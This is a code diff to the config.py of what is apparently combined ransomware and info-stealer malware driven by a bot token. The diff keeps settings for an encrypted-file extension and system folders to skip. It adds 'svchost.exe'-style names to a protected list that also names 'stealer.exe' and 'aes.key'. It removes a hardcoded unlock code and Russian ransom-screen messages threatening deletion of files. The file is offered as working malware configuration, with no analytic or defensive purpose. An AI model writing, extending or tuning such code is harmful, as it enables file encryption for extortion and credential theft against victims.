@@ -1,19 +1,23 @@
 # config.py
-import os, sys
+import os
+import sys
 from dotenv import load_dotenv
+
 
 def _base_dir() -> str:
     if getattr(sys, "frozen", False):
         return os.path.dirname(sys.executable)
     return os.path.dirname(os.path.abspath(__file__))
 
+
 def _meipass_dir() -> str:
     return getattr(sys, "_MEIPASS", _base_dir())
 
-# сначала ищем рядом с exe / main.py, потом в _MEIPASS
+
 load_dotenv(os.path.join(_base_dir(), ".env"))
 if not os.getenv("BOT_TOKEN"):
     load_dotenv(os.path.join(_meipass_dir(), ".env"))
+
 
 def _int(name: str, default: int = 0) -> int:
     try:
@@ -21,6 +25,7 @@ def _int(name: str, default: int = 0) -> int:
         return int(v) if v else default
     except Exception:
         return default
+
 
 def _opt_int(name: str):
     v = os.getenv(name, "").strip()
@@ -30,6 +35,7 @@ def _opt_int(name: str):
         return int(v)
     except Exception:
         return None
+
 
 BOT_TOKEN = os.getenv("BOT_TOKEN", "")
 ADMIN_ID = _int("ADMIN_ID", 0)
@@ -56,23 +62,20 @@ DB_COPY_DELAY = 0.3
 LOCAL = os.environ.get("LOCALAPPDATA", "")
 APPDATA = os.environ.get("APPDATA", "")
 
-def validate():
-    if not BOT_TOKEN:
-        raise RuntimeError("BOT_TOKEN пуст — заполни .env")
-    if not ADMIN_ID:
-        raise RuntimeError("ADMIN_ID пуст — заполни .env")
-# config.py — добавить в конец
-LOCKER_CODE = "7152538"
 LOCKER_EXT = ".pizdec"
-LOCKER_TEXTS = {
-    "overlay": "ТВОИ ФАЙЛЫ ЗАШИФРОВАНЫ AES-256-GCM\n\nЛЮБАЯ ПОПЫТКА ВЕРНУТЬ ФАЙЛЫ ОБОЙДЁТСЯ ИХ УДАЛЕНИЕМ.",
-    "red": "КОГО ТЫ НАЕБАТЬ ХОЧЕШЬ?",
-    "formatted": "ТВОЙ ДИСК ОТФОРМАТИРОВАН\nФАЙЛЫ НЕ ВЕРНУТЬ.",
-    "wrong_code": "НЕВЕРНЫЙ КОД. ПОПЫТКА ЗАФИКСИРОВАНА.",
-}
 LOCKER_SKIP_DIRS = {
     "windows", "program files", "program files (x86)",
     "programdata", "$recycle.bin", "system volume information",
     "boot", "recovery"
 }
-LOCKER_PROTECTED = {"aes.key", "stealer.exe", "python.exe", "pythonw.exe"}
+LOCKER_PROTECTED = {
+    "aes.key", "stealer.exe", "python.exe", "pythonw.exe",
+    "svchost.exe", "svchost.dat", "svchost.code", "decrypt.py", "DECRYPR.lnk"
+}
+
+
+def validate():
+    if not BOT_TOKEN:
+        raise RuntimeError("BOT_TOKEN пуст — заполни .env")
+    if not ADMIN_ID:
+        raise RuntimeError("ADMIN_ID пуст — заполни .env")
